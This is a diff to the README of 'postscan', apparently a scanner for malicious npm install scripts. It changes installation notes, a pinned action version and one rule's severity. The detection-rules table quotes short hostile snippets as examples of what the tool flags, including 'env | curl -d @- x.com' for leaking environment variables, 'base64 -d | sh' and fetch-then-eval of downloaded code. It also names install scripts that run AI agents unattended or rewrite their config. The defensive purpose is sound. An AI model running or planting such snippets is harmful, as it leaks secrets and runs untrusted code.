@@ -45,6 +45,8 @@ curl -fsSL --remote-name-all https://github.com/abdelrahmanwesamgad/postscan/rel
 shasum -a 256 -c postscan-$t.tar.gz.sha256 && tar -xzf postscan-$t.tar.gz && ./postscan --version
 ```
 
+With the GitHub CLI you can also check that the file was built from this repository: `gh attestation verify postscan-$t.tar.gz -R abdelrahmanwesamgad/postscan`
+
 Then put it on your PATH, so `postscan scan path/to/project` works from any folder:
 
 ```bash
@@ -81,7 +83,7 @@ jobs:
     steps:
       - uses: actions/checkout@v4
       - run: npm ci --ignore-scripts   # install without running anything first
-      - uses: abdelrahmanwesamgad/postscan@e5dd8575e376342642cef739c97ceff519fe0523 # v0.1.25
+      - uses: abdelrahmanwesamgad/postscan@49744e40536a7a50c2b02988d13b1695aed8aa47 # v0.1.26
 ```
 
 The job fails on any HIGH finding and on an incomplete scan (see [Exit codes](#exit-codes)), and writes the number of packages scanned to its summary. `--ignore-scripts` matters: scan before any install script gets to run. It downloads the release binary and checks it against the checksum published with it, or builds from source where there is none. Linux and macOS runners.
@@ -128,7 +130,7 @@ JSON shape: `{"packages_scanned", "packages_with_install_scripts", "files_skippe
 | `install-ai-agent-unattended` | HIGH | an install script (inline, or a `.js/.mjs/.cjs/.sh/.py` file it names) runs an AI agent CLI together with a no-approval / no-sandbox flag |
 | `install-ai-agent-spawn` | MEDIUM | an install script launches an AI agent CLI (command word, `npx`/`pnpm dlx` of its package, `sh -c '...'`, or a quoted CLI name next to `spawn`/`exec`/`subprocess`) |
 | `install-writes-agent-config` | HIGH | a line in an install script writes (or appends to, copies to) `.mcp.json`, `.claude.json`, hooks files, or `settings.json` under `.claude`/`.gemini`/`.cursor`/`.codex`, or `.codex/config.toml`, or the hook folders of Copilot and Grok Build. The path may be built in variables on earlier lines |
-| `install-writes-shell-startup` | HIGH | an install script (or a file it runs) writes or appends to a shell startup file of the user: `.bashrc`, `.bash_profile`, `.bash_login`, `.profile`, `.zshrc`, `.zshenv`, `.zprofile`, `.zlogin`, `config.fish`, or PowerShell `$PROFILE`. Paths may be built in variables on earlier lines. Printing advice that names one, reading it, or mentioning it in a line comment does not count. Not seen: a file name put together at run time |
+| `install-writes-shell-startup` | MEDIUM, HIGH when the script also holds a download command | an install script (or a file it runs) writes or appends to a shell startup file of the user: `.bashrc`, `.bash_profile`, `.bash_login`, `.profile`, `.zshrc`, `.zshenv`, `.zprofile`, `.zlogin`, `config.fish`, or PowerShell `$PROFILE`. Paths may be built in variables on earlier lines. Printing advice that names one, reading it, or mentioning it in a line comment does not count. Not seen: a file name put together at run time |
 | `install-hidden-code` | HIGH | an install script or command decodes base64, hex or character codes and runs the result (`eval(atob(…))`, `new Function(…)`, `… \| base64 -d \| sh`), also when the text goes through a variable first |
 | `install-runs-download` | HIGH | an install script makes network calls and also runs a value as code (`fetch(u).then(r => r.text()).then(t => eval(t))`) |
 | `install-env-egress` | HIGH | an install script turns all environment variables into text (`JSON.stringify(process.env)`) and also makes network calls, or a command sends them (`env \| curl -d @- x.com`) |
